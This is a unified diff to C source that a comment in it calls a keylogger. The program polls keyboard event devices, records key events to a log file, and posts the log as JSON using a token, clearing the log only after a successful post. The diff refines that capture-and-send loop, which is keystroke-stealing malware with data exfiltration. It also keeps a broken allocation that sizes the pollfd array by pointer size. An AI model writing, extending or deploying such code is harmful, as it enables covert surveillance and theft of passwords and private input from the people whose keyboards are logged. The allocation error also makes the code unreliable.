@@ -242,12 +242,13 @@ static int read_message(char *json, const char *path) {
     // you know what, if the file size is zero, we will cancel this ops;
     fseek(file, 0, SEEK_END);
     size_t nbytes = ftell(file);
+    // never forget to rewind;
+    rewind(file);
     if (nbytes == 0) {
         fprintf(stderr, "[error] : previous log file was empty, not exporting...\n");
         fclose(file);
         return -1;
     }
-
     char suffix[136];
     int tail = snprintf(suffix, sizeof suffix, "\",\"file\":\"%s\"}", filename);
     char *out = json + sprintf(json, "{\"encoding\":\"%s\",\"message\":\"", "utf8");
@@ -389,15 +390,20 @@ int main(void) {
             export_error = true;
         }
         if (!export_error) {
-            post(token, message);
+            int status = post(token, message);
+            if (status == 0) {
+                // open the logpath, in write mode, and truncate it after posting the message, only if posting was successful
+                logfile = fopen(logpath, "w");
+                if (!logfile) {
+                    logfile = NULL;
+                }
+                if (logfile) {
+                    // close if the stream opened in first place
+                    fclose(logfile);
+                }
+                logfile = NULL;
+            }
         }
-        // open the logpath, in write mode, and truncate it after posting the message;
-        logfile = fopen(logpath, "w");
-        if (!logfile) {
-            logfile = NULL;
-        }
-        fclose(logfile);
-        logfile = NULL;
     }
 
     // check for the log file if it exists in the path;
@@ -446,8 +452,8 @@ int main(void) {
     // rewind the directory pointer to start of the entry;
     rewinddir(evdir);
     // create a pollfd array;
-    struct pollfd *pfd = calloc(nevents, sizeof(struct pollfd *));
-    if (!pfd) {
+    struct pollfd *fds = calloc(nevents, sizeof(struct pollfd *));
+    if (!fds) {
         perror("calloc failed");
         closedir(evdir);
         return FAIL;
@@ -473,8 +479,8 @@ int main(void) {
             continue;
         }
 
-        pfd[count].fd = fd;
-        pfd[count].events = POLLIN;
+        fds[count].fd = fd;
+        fds[count].events = POLLIN;
         count++;
     }
 
@@ -483,11 +489,11 @@ int main(void) {
 
     if (count == 0) {
         fprintf(stderr, "[error] : poller => no readable event device found\n");
-        free(pfd);
+        free(fds);
         return EXIT_FAILURE;
     }
     while (true) {
-        if (poll(pfd, count, -1) == -1) {
+        if (poll(fds, count, -1) == -1) {
             if (errno == EINTR) {
                 continue;
             }
@@ -495,12 +501,13 @@ int main(void) {
             break;
         }
         for (nfds_t i = 0; i < count; i++) {
-            if (!(pfd[i].revents & POLLIN)) {
+            if (!(fds[i].revents & POLLIN)) {
                 continue;
             }
 
+            // from our previous iterations of keylogger, this is looping through each fd in pollfd;
             struct input_event event = {0};
-            while (read(pfd[i].fd, &event, sizeof(event)) == sizeof(event)) {
+            while (read(fds[i].fd, &event, sizeof(event)) == sizeof(event)) {
                 if (event.type != EV_KEY) {
                     continue;
                 }
@@ -548,9 +555,9 @@ int main(void) {
     }
 
     for (nfds_t i = 0; i < count; i++) {
-        close(pfd[i].fd);
+        close(fds[i].fd);
     }
-    free(pfd);
+    free(fds);
     return OK;
 }
 
